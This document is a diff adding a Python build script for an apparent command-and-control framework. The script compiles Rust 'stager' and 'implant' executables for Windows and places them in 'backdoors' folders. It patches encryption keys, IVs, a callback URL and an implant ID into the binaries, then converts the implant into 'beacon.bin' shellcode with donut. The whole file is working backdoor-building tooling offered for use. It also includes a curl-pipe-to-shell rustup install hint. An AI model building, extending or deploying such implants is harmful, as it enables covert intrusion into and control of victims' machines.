@@ -1,0 +1,203 @@
+# bab/build.py — cargo compilation, binary patching, donut conversion
+
+import os
+import shutil
+import subprocess
+from pathlib import Path
+
+from .ui       import section, ok, err, info
+from .config   import HERE, ROOT, BUILD_DIR, IMPLANT_OUT
+from .assemble import assemble_implant, assemble_stager
+
+# ── Implant config patcher ────────────────────────────────────────────────────────
+_MAGIC   = b'RIZZOCFG'
+_KEY_LEN = 32
+_IV_LEN  = 16
+_URL_LEN = 256
+_IMP_LEN = 64
+
+def _patch_binary(data: bytes, key: bytes, iv: bytes, url: bytes, imp_id: bytes) -> bytes:
+    idx = data.find(_MAGIC)
+    if idx == -1:
+        raise ValueError("RIZZOCFG magic not found — make sure this is the right binary")
+    buf = bytearray(data)
+    pos = idx + len(_MAGIC)
+    buf[pos:pos + _KEY_LEN] = key.ljust(_KEY_LEN, b'\x00');    pos += _KEY_LEN
+    buf[pos:pos + _IV_LEN]  = iv.ljust(_IV_LEN,  b'\x00');     pos += _IV_LEN
+    buf[pos:pos + _URL_LEN] = url.ljust(_URL_LEN, b'\x00');    pos += _URL_LEN
+    buf[pos:pos + _IMP_LEN] = imp_id.ljust(_IMP_LEN, b'\x00')
+    return bytes(buf)
+
+# ── Cargo environment ─────────────────────────────────────────────────────────────
+CARGO_TARGET = "x86_64-pc-windows-gnu"
+_cargo_bin   = Path(os.environ.get("CARGO_HOME", Path.home() / ".cargo")) / "bin"
+CARGO_ENV    = {**os.environ, "PATH": f"{_cargo_bin}:{os.environ.get('PATH', '')}"}
+
+def _find_cargo() -> str:
+    """Return path to cargo, searching common install locations."""
+    # Already on PATH
+    found = shutil.which("cargo")
+    if found:
+        return found
+    # rustup default: ~/.cargo/bin/cargo
+    candidate = _cargo_bin / ("cargo.exe" if os.name == "nt" else "cargo")
+    if candidate.exists():
+        return str(candidate)
+    raise FileNotFoundError(
+        "cargo not found.\n"
+        "  Install Rust:  curl --proto '=https' --tlsv1.2 -sSf https://sh.rustup.rs | sh\n"
+        "  Then add to PATH or restart your terminal."
+    )
+
+_DONUT_DOCKER_IMAGE = "kalilinux/kali-rolling"
+
+# ── Subprocess helper ─────────────────────────────────────────────────────────────
+def run_cmd(args: list, cwd=None, env=None) -> bool:
+    """Stream a subprocess, return True on success."""
+    proc = subprocess.Popen(
+        args, cwd=cwd, env=env or CARGO_ENV,
+        stdout=subprocess.PIPE, stderr=subprocess.STDOUT, text=True
+    )
+    for line in proc.stdout:
+        print(f"    {line.rstrip()}")
+    proc.wait()
+    return proc.returncode == 0
+
+# ── Build steps ───────────────────────────────────────────────────────────────────
+def compile_cargo(label: str) -> bool:
+    """Compile an already-assembled crate in BUILD_DIR/<label>/."""
+    section(f"Build {label}")
+    build_dir = BUILD_DIR / label
+
+    if not build_dir.exists():
+        err(f"Assembled crate not found at {build_dir} — assemble step must have failed.")
+        return False
+
+    info("Running cargo build --release …")
+    try:
+        cargo = _find_cargo()
+    except FileNotFoundError as e:
+        err(str(e))
+        return False
+    if not run_cmd(
+        [cargo, "build", "--release", f"--target={CARGO_TARGET}"],
+        cwd=build_dir, env=CARGO_ENV
+    ):
+        err(f"{label} build failed.")
+        return False
+
+    exe = build_dir / "target" / CARGO_TARGET / "release" / f"{label}.exe"
+    if not exe.exists():
+        err(f"Expected binary not found: {exe}")
+        return False
+
+    if label == "stager":
+        dest = ROOT / "backdoors" / "stagers" / "stager_release.exe"
+        dest.parent.mkdir(parents=True, exist_ok=True)
+    else:
+        dest = BUILD_DIR / f"{label}_release.exe"
+
+    shutil.copy2(exe, dest)
+    ok(f"{dest.relative_to(ROOT) if dest.is_relative_to(ROOT) else dest}  ({dest.stat().st_size // 1024} KB)")
+    return True
+
+def patch_stager(cfg: dict) -> bool:
+    section("Patch Stager Config")
+    src = ROOT / "backdoors" / "stagers" / "stager_release.exe"
+    if not src.exists():
+        err("stager_release.exe not found — build stager first.")
+        return False
+    data  = src.read_bytes()
+    magic = b'STAGERCFG'
+    idx   = data.find(magic)
+    if idx == -1:
+        err("STAGERCFG magic not found in stager binary.")
+        return False
+    key = cfg["key"].encode().ljust(32, b'\x00')[:32]
+    buf = bytearray(data)
+    pos = idx + len(magic)
+    buf[pos:pos + 32] = key
+    src.write_bytes(bytes(buf))
+    ok(f"Stager key patched  ({src.stat().st_size // 1024} KB)")
+    return True
+
+def patch_implant(cfg: dict) -> bool:
+    section("Patch Implant Config")
+    src = BUILD_DIR / "implant_release.exe"
+    tmp = BUILD_DIR / "implant_patched.exe"
+    if not src.exists():
+        err(f"implant_release.exe not found — build implant first.\n  (expected at {src})")
+        return False
+    try:
+        patched = _patch_binary(
+            src.read_bytes(),
+            cfg["key"].encode(),
+            cfg["iv"].encode(),
+            cfg["url"].encode(),
+            cfg["imp_id"].encode(),
+        )
+    except ValueError as e:
+        err(str(e))
+        return False
+    tmp.write_bytes(patched)
+    IMPLANT_OUT.mkdir(parents=True, exist_ok=True)
+    dest = IMPLANT_OUT / "implant_patched.exe"
+    shutil.copy2(tmp, dest)
+    ok(f"backdoors/implant/implant_patched.exe  ({dest.stat().st_size // 1024} KB)")
+    return True
+
+def donut_implant() -> bool:
+    section("Donut → shellcode")
+    src = BUILD_DIR / "implant_patched.exe"
+    if not src.exists():
+        err(f"implant_patched.exe not found — patch implant first.\n  (expected at {src})")
+        return False
+    IMPLANT_OUT.mkdir(parents=True, exist_ok=True)
+    out = IMPLANT_OUT / "beacon.bin"
+
+    if shutil.which("donut"):
+        if run_cmd(["donut", "-i", str(src), "-o", str(out), "-a", "2", "-e", "3", "-b", "1"]):
+            ok(f"backdoors/implant/beacon.bin  ({out.stat().st_size // 1024} KB)")
+            return True
+        err("donut binary failed.")
+        return False
+
+    if shutil.which("docker"):
+        info(f"donut not found locally — using Docker ({_DONUT_DOCKER_IMAGE}) …")
+        docker_cmd = (
+            "apt-get update -qq && apt-get install -y -qq donut && "
+            "donut -i /build/implant_patched.exe -o /work/backdoors/implant/beacon.bin -a 2 -e 3 -b 1"
+        )
+        if run_cmd([
+            "docker", "run", "--rm",
+            "-v", f"{BUILD_DIR}:/build",
+            "-v", f"{ROOT}:/work",
+            _DONUT_DOCKER_IMAGE,
+            "sh", "-c", docker_cmd,
+        ]):
+            ok(f"backdoors/implant/beacon.bin  ({out.stat().st_size // 1024} KB)")
+            return True
+        err("Docker donut run failed.")
+        return False
+
+    err("donut not available. Install donut or Docker — see README.")
+    return False
+
+# ── Compound build helpers ────────────────────────────────────────────────────────
+def build_stager(cfg: dict) -> bool:
+    if not assemble_stager():
+        return False
+    if compile_cargo("stager"):
+        return patch_stager(cfg)
+    return False
+
+def build_implant(cfg: dict) -> bool:
+    if not assemble_implant():
+        return False
+    if compile_cargo("implant"):
+        if patch_implant(cfg):
+            return donut_implant()
+    return False
+
+def build_all(cfg: dict) -> bool:
+    return build_stager(cfg) and build_implant(cfg)
